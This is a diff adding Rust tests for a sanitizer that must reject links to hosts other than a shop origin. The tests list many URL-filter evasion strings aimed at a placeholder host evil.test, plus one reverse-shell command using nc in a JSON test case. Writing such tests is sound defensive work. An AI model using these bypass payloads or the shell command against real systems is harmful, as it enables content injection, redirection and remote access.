@@ -512,3 +512,296 @@ fn test_canary_mint_stateless_bytes_matches_mint_stateless() {
         Some(id)
     );
 }
+
+const SHOP_ORIGIN: &str = "https://shop.example.com";
+
+fn accepted_for_shop<'a>(payloads: &[&'a str]) -> Vec<&'a str> {
+    payloads
+        .iter()
+        .copied()
+        .filter(|p| PassiveOnlySanitizer::sanitize(p, SHOP_ORIGIN).is_ok())
+        .collect()
+}
+
+#[test]
+fn test_sanitizer_reads_protocol_relative_hosts_like_a_browser() {
+    let accepted = accepted_for_shop(&[
+        "<a href=\"//@evil.test/x\">",
+        "//:80@evil.test/x",
+        "//user:pw@3325256705/x",
+        "<a href=\"//%65vil.test/x\">",
+        "//evil%2Etest/x",
+        "//%C3%A9vil.test/x",
+        "<a href=\"//évil.test/x\">",
+        "//evil\u{3002}test/x",
+        "//evil\u{ff0e}test/x",
+        "//evil\u{ff61}test/x",
+        "//evil\u{2024}test/x",
+        "//_evil.test/x",
+        "//-evil.test/x",
+        // A URL parser drops tabs and line breaks wherever they are in an attribute value.
+        "<a href=\"/\t/evil.test/x\">",
+        "<a href='/\r\n/evil.test/x'>",
+        "<a href=\"//\tevil.test/x\">",
+        "<script src=\"//evil\t.test/x\">",
+        "<script src=\"//evil.te\nst/x\">",
+        "<a href=\" /\t/evil.test/x\">",
+        "<a href=\"//shop.example.com\t.evil.test/x\">",
+        "<a href=\"//shop.example.com\nevil.test/x\">",
+    ]);
+    assert_eq!(accepted, Vec::<&str>::new(), "off-origin URLs passed the sanitizer");
+}
+
+#[test]
+fn test_sanitizer_reads_the_whole_authority_of_a_quoted_value() {
+    // In a quoted value only a slash, `?`, `#` or the closing quote ends the authority.
+    let accepted = accepted_for_shop(&[
+        "<a href=\"//,@evil.test/x\">",
+        "<a href=\"//shop.example.com;@evil.test/x\">",
+        "<a href=\"//shop.example.com'@evil.test/x\">",
+        "<a href='//shop.example.com\"@evil.test/x'>",
+        "<a href=\"//shop.example.com)}`,.evil.test/x\">",
+        "<a href=\"//shop.example.com @evil.test/x\">",
+        "<a href=\"//evil\t.test \">",
+        "<a href=//evil&Tab;.test/x>",
+        "<a href=//,@evil.test/x>",
+        "<style>a{background:url(//,@evil.test/x)}</style>",
+        r#"{"u":"//shop.example.com;@evil.test/x"}"#,
+        // Named entities that stay in the text are part of the host too.
+        "<a href=\"//evil&shy;.test/x\">",
+        "<a href=\"//&shy;evil.test/x\">",
+        "<a href=\"//&eacute;vil.test/x\">",
+        "<a href=\"//&lsqb;2001:db8::1]/x\">",
+        "<a href=\"//&lbrack;2001:db8::1]/x\">",
+        // Blanks after the opening quote are dropped as well.
+        "<a href = \" /\t/evil.test/x\">",
+        "{\"u\": \" /\\t/evil.test/x\"}",
+    ]);
+    assert_eq!(accepted, Vec::<&str>::new(), "off-origin URLs passed the sanitizer");
+
+    for benign in [
+        "<a href=\"//shop.example.com\">",
+        "<style>a{background:url(//shop.example.com);color:red}</style>",
+        "'//shop.example.com'.split('.')",
+        "[\"//shop.example.com\",\"a.b\"]",
+        // XPath: a bracket cannot be in a host, so no browser opens these.
+        "tree.xpath(\"//div[@class='a.b']\")",
+        "tree.xpath(\"//a[contains(@href,'page.html')]\")",
+        // An unquoted value ends at a blank.
+        "ASSET_HOST=//shop.example.com\nDB_HOST=db\n",
+        "call(//first\n\tobj.field)",
+        "x =//note\nfoo.bar()",
+        // Comments in source code that is sent as a JSON string.
+        r#"{"content":"//config\nmodule.exports = {}"}"#,
+        r#"{"content":"// Author: ops@corp.example\n// License: MIT\n"}"#,
+        r#"{"content":"// Maintainer: ops@corp.example\nconst a = 1;"}"#,
+        r#"{"content":"//TODO, see b.c\nfoo"}"#,
+    ] {
+        assert!(
+            PassiveOnlySanitizer::sanitize(benign, SHOP_ORIGIN).is_ok(),
+            "benign text must keep passing: {benign:?}"
+        );
+    }
+}
+
+#[test]
+fn test_sanitizer_url_checks_keep_benign_slash_text() {
+    for benign in [
+        "//@ts-ignore",
+        "//%s",
+        "//%d.%d",
+        "//è necessario",
+        "// see README.md",
+        "//--------",
+        "foo(); //chain\n\t.bar()",
+        "/\n/srv.bak\n",
+        "ls /\n/etc/hosts\n/srv/data.db",
+        "<a href=\"//shop.example.com/x\">",
+        "<a href=\"//shop.example.com\n/x\">",
+        "https://shop.example.com/a//b.c",
+    ] {
+        assert!(
+            PassiveOnlySanitizer::sanitize(benign, SHOP_ORIGIN).is_ok(),
+            "benign text must keep passing: {benign:?}"
+        );
+    }
+}
+
+#[test]
+fn test_sanitizer_decodes_blank_and_punctuation_entities_and_json_blanks() {
+    let accepted = accepted_for_shop(&[
+        "<a href=\"ht&Tab;tp://evil.test/x\">",
+        "<a href=\"h&NewLine;ttps://evil.test/x\">",
+        "<a href=\"//evil&period;test/x\">",
+        "<a href=\"//&commat;evil.test/x\">",
+        "<a href=\"//&percnt;65vil.test/x\">",
+        "<a href=\"//&lowbar;evil.test/x\">",
+        "<a href=\"/&Tab;/evil.test/x\">",
+        "<a href=/&Tab;/evil.test/x>",
+        "<a href=\"ht&amp;Tab;tp://evil.test/x\">",
+        r#"{"u":"ht\ttp://evil.test/x"}"#,
+        r#"{"u":"ht\ntp:\/\/evil.test/x"}"#,
+        r#"{"u":"ht\rtp://evil.test/x"}"#,
+        r#"{"u":"/\t/evil.test/x"}"#,
+        r#"{"text":"see\nhttps://evil.test/x"}"#,
+        r#"{"cmd":"ok\nnc -e /bin/sh 198.51.100.1 4444"}"#,
+    ]);
+    assert_eq!(accepted, Vec::<&str>::new(), "encoded blanks hid an off-origin URL");
+
+    for benign in [
+        r"a&b=c \n ok",
+        r"C:\temp\new",
+        r"C:\\temp\\new\\readme.txt",
+        r#"{"next":"https://shop.example.com\nnext line"}"#,
+        r#"{"log":"first line\n\tsecond line\r\n"}"#,
+        "50&percnt; off &lpar;today&rpar; &num;1&quest;",
+    ] {
+        assert!(
+            PassiveOnlySanitizer::sanitize(benign, SHOP_ORIGIN).is_ok(),
+            "benign text must keep passing: {benign:?}"
+        );
+    }
+}
+
+#[test]
+fn test_sanitizer_reads_the_whole_authority_of_a_full_url() {
+    let padded = format!("https://shop.example.com;{}@evil.test/x", "a".repeat(5_000));
+    let accepted = accepted_for_shop(&[
+        // Running text: the punctuation that ends a sentence is part of the URL when more follows.
+        "https://shop.example.com;@evil.test/x",
+        "https://shop.example.com,.evil.test/x",
+        "Visit https://shop.example.com,cdn.evil.test/x today",
+        "https://shop.example.com)@evil.test/x",
+        "https://shop.example.com]@evil.test:8443/x",
+        "https://shop.example.com}user:pw@evil.test",
+        "https://shop.example.com'@evil.test/x",
+        "https://shop.example.com`@evil.test/x",
+        "https://shop.example.com:443,@evil.test/x",
+        "https://shop.example.com;@%65vil.test/x",
+        "https://shop.example.com,%2eevil%2etest/x",
+        "https://shop.example.com,。evil。test/x",
+        "https://shop.example.com;@3325256705/x",
+        // Padding between the two hosts does not matter to a URL parser.
+        &padded,
+        // Attribute, CSS, script and JSON values.
+        "<a href=\"https://shop.example.com;@evil.test/x\">",
+        "<a href=\"https://shop.example.com @evil.test/x\">",
+        "<a href='https://shop.example.com\"@evil.test/x'>",
+        "<a href=https://shop.example.com,.evil.test/x>",
+        "<a href=https://shop.example.com<@evil.test/x>",
+        "<a href=\"https://shop.example.com\tevil.test/x\">",
+        "<a href=\"https://shop.example.com\tpany/x\">",
+        "<a href=\"https:shop.example.com\r\nmunity?x\">",
+        "<img srcset=\"/a.png 1x, https://shop.example.com;@evil.test/b.png 2x\">",
+        "<meta http-equiv=\"refresh\" content=\"0;url=https://shop.example.com;@evil.test/\">",
+        // The URL of a refresh reaches to the end of the attribute, blanks and line breaks included.
+        "<meta http-equiv=\"refresh\" content=\"0;url=https://shop.example.com @evil.test/\">",
+        "<meta http-equiv='refresh' content='0.5 , URL = https://shop.example.com @evil.test/'>",
+        "<meta http-equiv=\"refresh\" content=\"3; https://shop.example.com\tpany.test/\">",
+        "<meta http-equiv=\"refresh\" content=\"0;url=//shop.example.com @evil.test/\">",
+        "<meta http-equiv=\"refresh\" content=\"0;url=https: @evil.test/\">",
+        "<style>a{background:url(https://shop.example.com;@evil.test/x)}</style>",
+        "fetch(`https://shop.example.com;@evil.test/x`)",
+        r#"{"u":"https://shop.example.com;@evil.test/x"}"#,
+        r#"{"u":"https:\/\/shop.example.com,.evil.test\/x"}"#,
+    ]);
+    assert_eq!(accepted, Vec::<&str>::new(), "off-origin URLs passed the sanitizer");
+}
+
+#[test]
+fn test_sanitizer_reads_a_web_scheme_without_slashes_as_a_url() {
+    let padded = format!("https:{}@evil.test/x", "a".repeat(5_000));
+    let accepted = accepted_for_shop(&[
+        "https:evil.test/x",
+        "http:evil.test/x",
+        "HTTPS:evil.test",
+        "wss:evil.test/x",
+        "ftp:evil.test/x",
+        "http:3325256705/x",
+        "https:[2001:db8::1]/x",
+        "https:%65vil.test/x",
+        "https:@evil.test/x",
+        "https:;@evil.test/x",
+        "https:/;@evil.test/x",
+        "https:shop.example.com;@evil.test/x",
+        // A wildcard DNS record answers for any label in front of the domain.
+        "https:=x.evil.test/x",
+        "http:$x.evil.test/x",
+        "https:x=.evil.test/x",
+        // The second URL stands in the text that the first one already covers.
+        "https://shop.example.com;x@$https:$y.evil.test/x",
+        &padded,
+        "<a href=\"https:evil.test/x\">",
+        "<a href=\"https:\tevil.test/x\">",
+        "<a href=\"ht\ntps:evil.test/x\">",
+        "<a href=\"https: @evil.test/x\">",
+        "<a href=\"https:a@;x.evil.test/x\">",
+        "https:3325256705:/x",
+        "https:%33325256705./x",
+        // A dot at the end names the root of the DNS and changes nothing.
+        "http:3325256705./x",
+        "<a href=\"//3325256705./x\">",
+        "<a href=\"//a@3325256705:/x\">",
+        "<a href=\"//=x.evil.test./x\">",
+        "https:;%2eevil.test%2e/x",
+        "https://shop.example.com,.evil.test%2e/x",
+        "https:$x.evil.test.:443/x",
+        "https:;https:3325256705:/x",
+        "https://shop.example.com;@evil.test,https://shop.example.com/x",
+        "<a href=\"//=x.evil.test/x\">",
+        "<a href=\"//a@;x.evil.test/x\">",
+        "<a href=\"https&colon;evil.test/x\">",
+        r#"{"u":"http:evil.test/x"}"#,
+    ]);
+    assert_eq!(accepted, Vec::<&str>::new(), "off-origin URLs passed the sanitizer");
+}
+
+#[test]
+fn test_sanitizer_full_url_checks_keep_benign_text() {
+    for benign in [
+        "See https://shop.example.com, https://shop.example.com/help; then (https://shop.example.com).",
+        "[home](https://shop.example.com). Mail ops@corp.example",
+        "[a](https://shop.example.com),[ops@corp.example](mailto:ops@corp.example)",
+        "<https://shop.example.com>, ops@corp.example",
+        "<p>https://shop.example.com<br>ops@corp.example</p>",
+        "https://shop.example.com,https://shop.example.com:443",
+        "CORS_ORIGINS=https://shop.example.com,https://shop.example.com/b",
+        "['https://shop.example.com','ops@corp.example','a.b.c']",
+        "'https://shop.example.com'.split('.')",
+        "`https://shop.example.com`,`ops@corp.example`",
+        "\"see https://shop.example.com\"@en .",
+        r#"{"note":"see https://shop.example.com","mail":"ops@corp.example"}"#,
+        r#"{"content":"https://shop.example.com\nhttps://shop.example.com/b\nThanks"}"#,
+        r#"{"content":"https://shop.example.com\nThanks"}"#,
+        "<a href=\"https://shop.example.com\n/x\">",
+        "Content-Type: https://shop.example.com;charset=utf-8",
+        "https://shop.example.com,1.5",
+        "a{background:url(https://shop.example.com);color:red}@media print{b{color:red}}",
+        "<meta http-equiv=\"refresh\" content=\"5;url=https://shop.example.com/a b\"> ops@corp.example",
+        "<meta http-equiv=\"refresh\" content=\"5; url=//shop.example.com\">",
+        // A scheme name, not a URL.
+        "https:shop.example.com/x",
+        "http: 8080",
+        "ports: http:8080, https:443",
+        "http:\n  listen: 192.0.2.1",
+        "http:\nserver.port: 80",
+        "<http:binding verb=\"GET\"/>",
+        "scope http:route or http:api_key",
+        "Protocols: ftp:, http:, https:",
+        r#"{"protocol":"https:","host":"db.corp.example"}"#,
+        r#"{"note":"http: use port 80. See the manual, chapter 2.b"}"#,
+        "if (location.protocol === 'https:') a.b.c()",
+    ] {
+        assert!(
+            PassiveOnlySanitizer::sanitize(benign, SHOP_ORIGIN).is_ok(),
+            "benign text must keep passing: {benign:?}"
+        );
+    }
+    // Every unit reaches the look-ahead for the rest of the authority.
+    for unit in ["http:;", "http:a", "(http:", "(http:;http:", "\"http:'http:", "https:a,", "https:é.,"] {
+        let flood = unit.repeat(200_000 / unit.len());
+        let started = std::time::Instant::now();
+        assert!(PassiveOnlySanitizer::sanitize(&flood, SHOP_ORIGIN).is_ok(), "{unit:?}");
+        assert!(started.elapsed().as_secs() < 5, "{unit:?} took {:?}", started.elapsed());
+    }
+}
